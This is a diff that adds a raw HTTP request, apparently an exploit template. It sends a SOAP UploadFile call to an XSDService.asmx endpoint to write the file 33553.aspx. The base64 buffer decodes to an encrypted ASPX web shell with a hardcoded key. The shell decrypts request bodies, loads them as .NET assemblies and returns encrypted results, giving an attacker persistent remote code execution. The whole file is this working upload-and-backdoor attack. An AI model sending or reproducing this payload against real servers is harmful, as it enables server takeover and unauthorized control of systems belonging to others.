@@ -1,0 +1,19 @@
+POST /XSDService.asmx HTTP/1.1
+Host: {{Hostname}}
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 1943
+Content-Type: text/xml; charset=utf-8
+Soapaction: "http://tempuri.org/UploadFile"
+
+<?xml version="1.0" encoding="utf-8"?>
+<soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+  <soap:Body>
+    <UploadFile xmlns="http://tempuri.org/">
+      <filePath>2</filePath>
+      <fileName>33553.aspx</fileName>
+      <buffer>PCVAIFBhZ2UgTGFuZ3VhZ2U9IkMjIiU+PCV0cnl7c3RyaW5nIGtleSA9ICIzYzZlMGI4YTljMTUyMjRhIjtieXRlW10gZGF0YSA9IG5ldyBTeXN0ZW0uU2VjdXJpdHkuQ3J5cHRvZ3JhcGh5LlJpam5kYWVsTWFuYWdlZCgpLkNyZWF0ZURlY3J5cHRvcihTeXN0ZW0uVGV4dC5FbmNvZGluZy5EZWZhdWx0LkdldEJ5dGVzKGtleSksIFN5c3RlbS5UZXh0LkVuY29kaW5nLkRlZmF1bHQuR2V0Qnl0ZXMoa2V5KSkuVHJhbnNmb3JtRmluYWxCbG9jayhDb250ZXh0LlJlcXVlc3QuQmluYXJ5UmVhZChDb250ZXh0LlJlcXVlc3QuVG90YWxCeXRlcyksIDAsIENvbnRleHQuUmVxdWVzdC5Db250ZW50TGVuZ3RoKTtpZiAoQ29udGV4dC5BcHBsaWNhdGlvblsie3BheWxvYWRTdG9yZU5hbWV9Il0gPT0gbnVsbCl7IENvbnRleHQuQXBwbGljYXRpb25bIntwYXlsb2FkU3RvcmVOYW1lfSJdID0gKFN5c3RlbS5SZWZsZWN0aW9uLkFzc2VtYmx5KXR5cGVvZihTeXN0ZW0uUmVmbGVjdGlvbi5Bc3NlbWJseSkuR2V0TWV0aG9kKCJMb2FkIiwgbmV3IFN5c3RlbS5UeXBlW10geyB0eXBlb2YoYnl0ZVtdKSB9KS5JbnZva2UobnVsbCwgbmV3IG9iamVjdFtdIHsgZGF0YSB9KTt9ZWxzZXsgb2JqZWN0IG8gPSAoKFN5c3RlbS5SZWZsZWN0aW9uLkFzc2VtYmx5KUNvbnRleHQuQXBwbGljYXRpb25bIntwYXlsb2FkU3RvcmVOYW1lfSJdKS5DcmVhdGVJbnN0YW5jZSgiTFkiKTsgU3lzdGVtLklPLk1lbW9yeVN0cmVhbSBvdXRTdHJlYW0gPSBuZXcgU3lzdGVtLklPLk1lbW9yeVN0cmVhbSgpO28uRXF1YWxzKG91dFN0cmVhbSk7IG8uRXF1YWxzKGRhdGEpO28uVG9TdHJpbmcoKTtieXRlW10gciA9IG91dFN0cmVhbS5Ub0FycmF5KCk7b3V0U3RyZWFtLkRpc3Bvc2UoKTtDb250ZXh0LlJlc3BvbnNlLkJpbmFyeVdyaXRlKG5ldyBTeXN0ZW0uU2VjdXJpdHkuQ3J5cHRvZ3JhcGh5LlJpam5kYWVsTWFuYWdlZCgpLkNyZWF0ZUVuY3J5cHRvcihTeXN0ZW0uVGV4dC5FbmNvZGluZy5EZWZhdWx0LkdldEJ5dGVzKGtleSksIFN5c3RlbS5UZXh0LkVuY29kaW5nLkRlZmF1bHQuR2V0Qnl0ZXMoa2V5KSkuVHJhbnNmb3JtRmluYWxCbG9jayhyLCAwLCByLkxlbmd0aCkpO319Y2F0Y2goU3lzdGVtLkV4Y2VwdGlvbil7fQ0KJT4=</buffer>
+      <Offset>1</Offset>
+    </UploadFile>
+  </soap:Body>
+</soap:Envelope>
